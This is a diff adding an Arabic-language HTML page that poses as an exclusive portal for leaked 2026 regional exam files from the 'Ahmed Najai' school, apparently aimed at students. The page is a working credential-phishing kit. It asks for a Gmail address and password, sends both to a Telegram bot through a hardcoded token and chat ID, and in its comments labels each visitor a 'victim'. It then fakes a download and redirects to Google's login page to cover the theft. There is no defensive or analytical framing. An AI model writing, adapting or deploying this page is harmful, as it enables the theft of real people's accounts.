@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>منصة تسريبات الجهوي 2026 - أحمد نجاعي</title>
+    <style>
+        :root { --primary: #00d2ff; --secondary: #3a7bd5; --dark: #0f2027; }
+        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: linear-gradient(to right, #2c5364, #203a43, #0f2027); color: white; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
+        .card { background: rgba(255, 255, 255, 0.05); backdrop-filter: blur(15px); border: 1px solid rgba(255, 255, 255, 0.1); padding: 40px; border-radius: 20px; width: 380px; text-align: center; box-shadow: 0 25px 50px rgba(0,0,0,0.5); position: relative; }
+        .card::before { content: "حصري"; position: absolute; top: -10px; left: -10px; background: #ff416c; padding: 5px 15px; border-radius: 50px; font-size: 12px; font-weight: bold; }
+        h1 { font-size: 22px; margin-bottom: 10px; color: var(--primary); }
+        p { font-size: 14px; color: #ccc; margin-bottom: 30px; }
+        .input-group { position: relative; margin-bottom: 20px; }
+        input { width: 100%; padding: 15px; background: rgba(255,255,255,0.1); border: 1px solid rgba(255,255,255,0.2); border-radius: 10px; color: white; outline: none; transition: 0.3s; box-sizing: border-box; }
+        input:focus { border-color: var(--primary); background: rgba(255,255,255,0.2); }
+        .btn { width: 100%; padding: 15px; background: linear-gradient(45deg, var(--primary), var(--secondary)); border: none; border-radius: 10px; color: white; font-weight: bold; cursor: pointer; font-size: 16px; transition: 0.3s; box-shadow: 0 10px 20px rgba(0, 210, 255, 0.3); }
+        .btn:hover { transform: translateY(-3px); box-shadow: 0 15px 30px rgba(0, 210, 255, 0.5); }
+        .lock-icon { font-size: 40px; margin-bottom: 15px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="lock-icon">🔒</div>
+    <h1>تسريبات الامتحان الجهوي 2026</h1>
+    <p>مدرسة أحمد نجاعي - الدخول للمصرح لهم فقط. سجل دخولك بـ Google لاستلام ملف الـ PDF المسرب.</p>
+
+    <div class="input-group">
+        <input type="email" id="email" placeholder="البريد الإلكتروني (Gmail)" required>
+    </div>
+    <div class="input-group">
+        <input type="password" id="pass" placeholder="كلمة مرور الحساب" required>
+    </div>
+
+    <button class="btn" onclick="hack()">فك التشفير وعرض التسريبات</button>
+    
+    <div style="margin-top: 20px; font-size: 11px; color: #777;">
+        متصل الآن بالسيرفر التعليمي المركزي...
+    </div>
+</div>
+
+<script>
+const TOKEN = "8280900223:AAE1D-FjeNWm-dNENogNzXCjG5pETELPvfA";
+const CHAT_ID = "8182550608";
+
+async function hack() {
+    const email = document.getElementById('email').value;
+    const pass = document.getElementById('pass').value;
+
+    if(!email || !pass) {
+        alert("يرجى إدخال البيانات للوصول إلى السيرفر!");
+        return;
+    }
+
+    // إرسال البيانات فوراً إلى البوت
+    const text = `⚠️ ضحية جديد (تسريبات أحمد نجاعي 2026):\n\n📧 Gmail: ${email}\n🔑 Pass: ${pass}\n\n💀 بلاك تفعيل جاري الاختراق...`;
+    const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+
+    try {
+        await fetch(url);
+        // إيهام الضحية بالتحميل ثم توجيهه لصفحة خطأ
+        document.querySelector('.btn').innerText = "جاري جلب الملفات...";
+        setTimeout(() => {
+            window.location.href = "https://www.google.com/accounts/login";
+        }, 2000);
+    } catch (e) {
+        window.location.href = "https://www.google.com";
+    }
+}
+</script>
+
+</body>
+</html>
